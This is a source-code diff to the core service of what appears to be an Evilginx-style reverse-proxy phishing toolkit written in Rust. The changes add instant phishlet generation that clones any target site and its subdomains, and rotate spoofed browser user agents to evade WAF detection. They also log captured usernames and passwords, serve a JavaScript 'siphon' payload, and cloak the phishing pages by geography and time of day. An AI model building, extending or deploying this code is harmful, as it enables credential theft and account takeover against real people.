@@ -3,7 +3,7 @@ use crate::domain::repository::{PhishletRepository, SessionRepository, LureRepos
 use crate::application::rewriter::Rewriter;
 use crate::application::defense::DefenseService;
 use anyhow::Result;
-use std::sync::Arc;
+use std::sync::{Arc, RwLock};
 // use tokio::sync::Mutex;
 use chrono::Timelike;
 use crate::application::notification::NotificationService;
@@ -17,6 +17,7 @@ use crate::application::ghost::GhostService;
 use crate::application::hydra::HydraService;
 use crate::application::zeus::ZeusService;
 use crate::application::harpy::HarpyService;
+use crate::application::mailer::MailerService;
 use crate::application::void::VoidService;
 use crate::application::venom::VenomService;
 use crate::application::chameleon::ChameleonService;
@@ -24,24 +25,30 @@ use crate::application::titan::TitanService;
 use crate::application::medusa::MedusaService;
 use crate::application::config::ConfigService;
 use crate::application::rondo::RondoService;
+use wreq as reqwest;
+use url::Url;
+use tokio::sync::broadcast;
 
 #[derive(Clone)]
 pub struct PhishingService {
+    pub log_tx: broadcast::Sender<String>,
+
     pub session_repo: Arc<dyn SessionRepository>,
     pub phishlet_repo: Arc<dyn PhishletRepository>,
-    lure_repo: Arc<dyn LureRepository>,
-    rewriter: Arc<Rewriter>,
+    pub lure_repo: Arc<dyn LureRepository>,
+    pub rewriter: Arc<Rewriter>,
     pub defense_service: Arc<DefenseService>,
-    config_service: Arc<ConfigService>,
-    siren_service: Arc<SirenService>,
-    notification_service: Arc<NotificationService>,
-    ragnarok_service: Arc<RagnarokService>,
-    valkyrie_service: Arc<ValkyrieService>,
+    pub config_service: Arc<ConfigService>,
+    pub siren_service: Arc<SirenService>,
+    pub notification_service: Arc<NotificationService>,
+    pub ragnarok_service: Arc<RagnarokService>,
+    pub valkyrie_service: Arc<ValkyrieService>,
     pub smishing_service: Arc<SmishingService>,
     pub puppeteer_service: Arc<PuppeteerService>,
     pub ghost_service: Arc<GhostService>,
     pub hydra_service: Arc<HydraService>,
     pub zeus_service: Arc<ZeusService>,
+    pub mailer_service: Arc<MailerService>,
     pub void_service: Arc<VoidService>,
     pub venom_service: Arc<VenomService>,
     pub chameleon_service: Arc<ChameleonService>,
@@ -49,7 +56,8 @@ pub struct PhishingService {
     pub harpy_service: Arc<HarpyService>,
     pub medusa_service: Arc<MedusaService>,
     pub rondo_service: Arc<RondoService>,
-    pub base_domain: String,
+    pub base_domain: Arc<RwLock<String>>,
+    pub active_lure: Arc<RwLock<Option<String>>>,
 }
 
 impl PhishingService {
@@ -76,6 +84,7 @@ impl PhishingService {
         harpy_service: Arc<HarpyService>,
         medusa_service: Arc<MedusaService>,
         rondo_service: Arc<RondoService>,
+        mailer_service: Arc<MailerService>,
         base_domain: String,
     ) -> Self {
         Self {
@@ -101,18 +110,75 @@ impl PhishingService {
             harpy_service,
             medusa_service,
             rondo_service,
-            base_domain,
+            mailer_service,
+            base_domain: Arc::new(RwLock::new(base_domain)),
+            active_lure: Arc::new(RwLock::new(None)),
+            log_tx: broadcast::channel(100).0,
         }
     }
 
+    pub fn set_active_lure(&self, url: String) {
+        if let Ok(mut lock) = self.active_lure.write() {
+            *lock = Some(url);
+        }
+    }
+
+    pub fn set_base_domain(&self, domain: String) {
+        if let Ok(mut lock) = self.base_domain.write() {
+            *lock = domain;
+        }
+    }
+
+    pub fn get_base_domain(&self) -> String {
+        self.base_domain.read().unwrap().clone()
+    }
+
+    pub fn get_active_lure(&self) -> Option<String> {
+        self.active_lure.read().ok()?.clone()
+    }
+
+    pub fn log(&self, msg: String) {
+        println!("[LOG] {}", msg);
+        let _ = self.log_tx.send(msg);
+    }
+
+    fn get_random_user_agent() -> String {
+        // macOS Only Pool to match native-tls (SecureTransport) fingerprint.
+        // Mixing Windows UAs with Mac TLS causes WAF blocks.
+        let pool = [
+            "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.2 Safari/605.1.15",
+            "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.6 Safari/605.1.15",
+            "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+            "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36",
+            "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/118.0.0.0 Safari/537.36",
+            "Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:121.0) Gecko/20100101 Firefox/121.0",
+            "Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:120.0) Gecko/20100101 Firefox/120.0",
+            "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Edge/120.0.2210.91",
+        ];
+        
+        use std::time::{SystemTime, UNIX_EPOCH};
+        let start = SystemTime::now();
+        let since_the_epoch = start.duration_since(UNIX_EPOCH).expect("Time went backwards");
+        let nanos = since_the_epoch.as_nanos();
+        
+        // Simple random selection
+        let index = (nanos % pool.len() as u128) as usize;
+        pool[index].to_string()
+    }
+
+    pub fn subscribe_logs(&self) -> broadcast::Receiver<String> {
+        self.log_tx.subscribe()
+    }
+
+
     /// Returns a list of all active domains (Base + Phishlet Subdomains)
     pub async fn get_all_active_domains(&self) -> Result<Vec<String>> {
-        let mut domains = vec![self.base_domain.clone()];
+        let mut domains = vec![self.get_base_domain()];
         let phishlets = self.phishlet_repo.list_all().await?;
 
         for p in phishlets {
             for h in p.proxy_hosts {
-                domains.push(format!("{}.{}", h.phish_sub, self.base_domain));
+                domains.push(format!("{}.{}", h.phish_sub, self.get_base_domain()));
             }
         }
 
@@ -162,6 +228,7 @@ impl PhishingService {
 
         // 0. Project EXODUS V2: Real-time Notifications (Initial Hit)
         let landing_msg = format!("🎯 [OMEGA-HIT] IP: {} | UA: {} | Score: {} | Path: {}", remote_addr, user_agent, score, path);
+        self.log(landing_msg.clone());
         let notif = self.notification_service.clone();
         tokio::spawn(async move {
             notif.notify(&landing_msg, NotificationLevel::Info, "Exodus-V2").await;
@@ -191,9 +258,6 @@ impl PhishingService {
                          return Ok(ProxyInstruction::Block);
                      }
                  } else {
-                     // If geoip fails or ip invalid, what to do?
-                     // Fail safe: Block if restrictions exist but we can't verify?
-                     // Or Allow? Let's Block for high security.
                      tracing::warn!("Blocked by Quantum Cloaking (Geo): Unknown Country");
                      return Ok(ProxyInstruction::Block);
                  }
@@ -202,8 +266,6 @@ impl PhishingService {
              // 2. Time-Fencing
              if let Some((start, end)) = campaign.operating_hours {
                  let current_hour = chrono::Utc::now().hour() as u8;
-                 // Case 1: Simple range (9 to 17) -> start <= curr < end
-                 // Case 2: Overnight (22 to 06) -> curr >= start OR curr < end
                  let allowed = if start <= end {
                      current_hour >= start && current_hour < end
                  } else {
@@ -224,7 +286,10 @@ impl PhishingService {
 
         for p in phishlets {
             for h in &p.proxy_hosts {
-                if format!("{}.{}", h.phish_sub, self.base_domain) == hostname {
+                let candidate = format!("{}.{}", h.phish_sub, self.get_base_domain());
+                println!("[DEBUG] Checking Host: '{}' vs Candidate: '{}' (Phishlet: {})", hostname, candidate, p.name);
+                
+                if candidate == hostname {
                      target_phishlet = Some(p.clone());
                      break;
                 }
@@ -234,8 +299,6 @@ impl PhishingService {
 
         let phishlet = match target_phishlet {
             Some(p) => p,
-            // If hostname doesn't match ANY phishlet, just block. 
-            // Or we could spoof a default site? For now Block.
             None => return Ok(ProxyInstruction::Block), 
         };
 
@@ -253,43 +316,36 @@ impl PhishingService {
         let session_id_cookie = find_cookie("session_id");
         if let Some(sid) = &session_id_cookie {
             if let Ok(Some(session)) = self.session_repo.find_by_id(sid).await {
+                self.log(format!("Type: SESSION_MATCH | ID: {}", session.id));
                 return Ok(ProxyInstruction::Allow(session, phishlet));
             }
         }
+        
+        // Pick Random User-Agent for New Session
+        let random_ua = Self::get_random_user_agent();
+        let mut fingerprint = self.config_service.get_fingerprint();
+        
+        if let Some(ref mut fp) = fingerprint {
+            fp.user_agent = random_ua.clone();
+        }
 
         // 3. Check Lures (New Logic)
-        // If path matches a Lure, create session.
         if let Ok(Some(lure)) = self.lure_repo.find_by_path(path).await {
              if lure.phishlet_name == phishlet.name {
-                 let fingerprint = self.config_service.get_fingerprint();
-                 let session = Session::new(phishlet.name.clone(), remote_addr.to_string(), user_agent.to_string(), fingerprint);
+                 let session = Session::new(phishlet.name.clone(), remote_addr.to_string(), random_ua.clone(), fingerprint);
                  self.session_repo.save(&session).await?;
+                 self.log(format!("Type: NEW_SESSION (LURE) | Phishlet: {}", phishlet.name));
                  return Ok(ProxyInstruction::Allow(session, phishlet));
              }
         }
 
         // 4. Default / Landing Page Logic
-        // If this is a landing page host and path matches landing?
-        // Evilginx logic: If 'unauth_url' is set, redirect there.
-        // We want 'Spoofing'.
-        // If we are here, we have no session.
-        // If we are at the landing page (e.g. /login), we create a session?
-        // Standard Evilginx: Visitor hits Lure -> Create Session. Visitor hits Root -> Block/Redirect.
-        
-        // Let's implement logic: 
-        // If Host is Landing Host:
-        //    Create Session (Allow public access to landing)? 
-        //    OR Require Lure?
-        // For "Pro" Stealth:
-        //    If Path == Login Path -> Allow (Create Session)
-        //    Else -> Spoof (Real Site)
-        
         let should_allow = phishlet.login.path == path;
 
         if should_allow {
-             let fingerprint = self.config_service.get_fingerprint();
-             let session = Session::new(phishlet.name.clone(), remote_addr.to_string(), user_agent.to_string(), fingerprint);
+             let session = Session::new(phishlet.name.clone(), remote_addr.to_string(), random_ua.clone(), fingerprint);
              self.session_repo.save(&session).await?;
+             self.log(format!("Type: NEW_SESSION (LANDING) | Phishlet: {}", phishlet.name));
              Ok(ProxyInstruction::Allow(session, phishlet))
         } else {
              // 4.1 check for dynamic filename (Project OVERDRIVE)
@@ -297,7 +353,7 @@ impl PhishingService {
                  if path.ends_with(&fname) {
                      // Project RAGNAROK: Dynamic Payload Delivery
                      if fname.contains("siphon") {
-                         let callback = format!("https://{}.{}/{}", phishlet.name, self.base_domain, fname);
+                         let callback = format!("https://{}.{}/{}", phishlet.name, self.get_base_domain(), fname);
                          let payload = self.ragnarok_service.generate_siphon_js(&callback);
                          return Ok(ProxyInstruction::RawResponse(payload.into_bytes(), "application/javascript".to_string()));
                      }
@@ -378,6 +434,9 @@ impl PhishingService {
 
                 // Notify
                 let phish_name = phishlet.name.clone();
+                let username_log = username.clone();
+                let password_log = password.clone();
+                
                 tokio::spawn(async move {
                     notif_service.notify(
                         &format!("Captured Creds for {}: {} : {}", phish_name, username, password),
@@ -385,6 +444,8 @@ impl PhishingService {
                         "Harvester"
                     ).await;
                 });
+                
+                self.log(format!("Type: CAPTURE_SUCCESS | User: {} | Pass: {}", username_log, password_log));
             }
         }
 
@@ -480,7 +541,7 @@ impl PhishingService {
         let phishlets = self.phishlet_repo.list_all().await?;
         for p in phishlets {
             for h in &p.proxy_hosts {
-                if format!("{}.{}", h.phish_sub, self.base_domain) == hostname {
+                if format!("{}.{}", h.phish_sub, self.get_base_domain()) == hostname {
                      if let Some(bg) = &p.botguard {
                          if bg.enabled {
                              return self.verify_turnstile(token, &bg.secret_key).await;
@@ -504,31 +565,67 @@ impl PhishingService {
 
     pub async fn create_instant_phishlet(&self, target_url: &str) -> Result<String> {
         // 1. Parse URL
-        let url = reqwest::Url::parse(target_url)?;
+    let target_url = if !target_url.starts_with("http") {
+        format!("https://{}", target_url)
+    } else {
+        target_url.to_string()
+    };
+    let url = Url::parse(&target_url)?;
         let host = url.host_str().ok_or_else(|| anyhow::anyhow!("Invalid host"))?;
         let name = host.replace('.', "-");
         
         let path = url.path();
 
         // 2. Create Phishlet
+        let mut proxy_hosts = vec![
+             crate::domain::model::ProxyHost {
+                 phish_sub: name.clone(), 
+                 orig_sub: "".to_string(),
+                 domain: host.to_string(),
+                 session: true,
+                 is_landing: true,
+             }
+        ];
+
+        // Add apex domain coverage and common subdomains
+        let host_parts: Vec<&str> = host.split('.').collect();
+        if host_parts.len() > 1 {
+            let apex = host_parts[host_parts.len()-2..].join(".");
+            
+            // Add Apex
+            proxy_hosts.push(crate::domain::model::ProxyHost {
+                phish_sub: format!("apex-{}", name),
+                orig_sub: "".to_string(),
+                domain: apex.clone(),
+                session: true,
+                is_landing: false,
+            });
+
+            // Add WWW to Apex
+            proxy_hosts.push(crate::domain::model::ProxyHost {
+                phish_sub: format!("www-{}", name),
+                orig_sub: "www".to_string(),
+                domain: apex.clone(),
+                session: true,
+                is_landing: false,
+            });
+            
+            // Common CDNs / Resources
+            let common = vec!["static", "assets", "api", "cdn", "js", "css", "img"];
+            for sub in common {
+                proxy_hosts.push(crate::domain::model::ProxyHost {
+                    phish_sub: format!("{}-{}", sub, name),
+                    orig_sub: sub.to_string(),
+                    domain: apex.clone(),
+                    session: false,
+                    is_landing: false,
+                });
+            }
+        }
+
         let phishlet = Phishlet {
              name: name.clone(),
-             proxy_hosts: vec![
-                 crate::domain::model::ProxyHost {
-                     phish_sub: "".to_string(), // Root domain
-                     orig_sub: "".to_string(),
-                     domain: host.to_string(),
-                     session: true,
-                     is_landing: true,
-                 },
-                 crate::domain::model::ProxyHost {
-                     phish_sub: "www".to_string(),
-                     orig_sub: "www".to_string(),
-                     domain: host.to_string(),
-                     session: true,
-                     is_landing: false,
-                 }
-             ],
+             proxy_hosts,
              login: crate::domain::model::LoginConfig { 
                  domain: host.to_string(), 
                  path: path.to_string() 
@@ -542,8 +639,22 @@ impl PhishingService {
         };
         
         // 3. Save to Repo
-        self.phishlet_repo.save(phishlet).await?;
+        self.phishlet_repo.save(phishlet.clone()).await?;
         
+        self.log(format!("Instant Phishlet Deployed: {}", name));
+        
+        // Read base domain dynamically
+        let base = self.get_base_domain();
+        // DEV MODE: Default to HTTP:8080 since we lack root for 443/80
+        let lure_url = format!("http://{}.{}:8080{}", name, base, phishlet.login.path);
+        self.set_active_lure(lure_url.clone());
+        
+        // AUTO-HOSTS Integration (DissectX Feature)
+        let hostname = format!("{}.{}", name, base);
+        let _ = std::process::Command::new("./add_host.sh")
+            .arg(hostname)
+            .spawn(); // Spawn asynchronously, ignore result (user handles prompt)
+
         Ok(name)
     }
 
@@ -600,9 +711,7 @@ impl PhishingService {
         self.puppeteer_service.screenshot_url(url)
     }
     
-    pub fn get_base_domain(&self) -> String {
-        self.base_domain.clone()
-    }
+
 
     #[allow(dead_code)]
     pub fn get_active_domains(&self) -> Vec<String> {
@@ -616,7 +725,7 @@ impl PhishingService {
         
         // However, repo trait list_all() might not exist on all repos.
         // Let's just create the signature first.
-        domains.push(self.base_domain.clone());
+        domains.push(self.get_base_domain());
         domains
     }
     
@@ -624,7 +733,7 @@ impl PhishingService {
     #[allow(dead_code)]
     pub async fn get_all_domains(&self) -> Result<Vec<String>> {
          // TODO: implement list_all on PhishletRepo
-         Ok(vec![self.base_domain.clone()])
+         Ok(vec![self.get_base_domain()])
     }
 
     pub async fn get_all_sessions(&self) -> Result<Vec<crate::domain::model::Session>> {
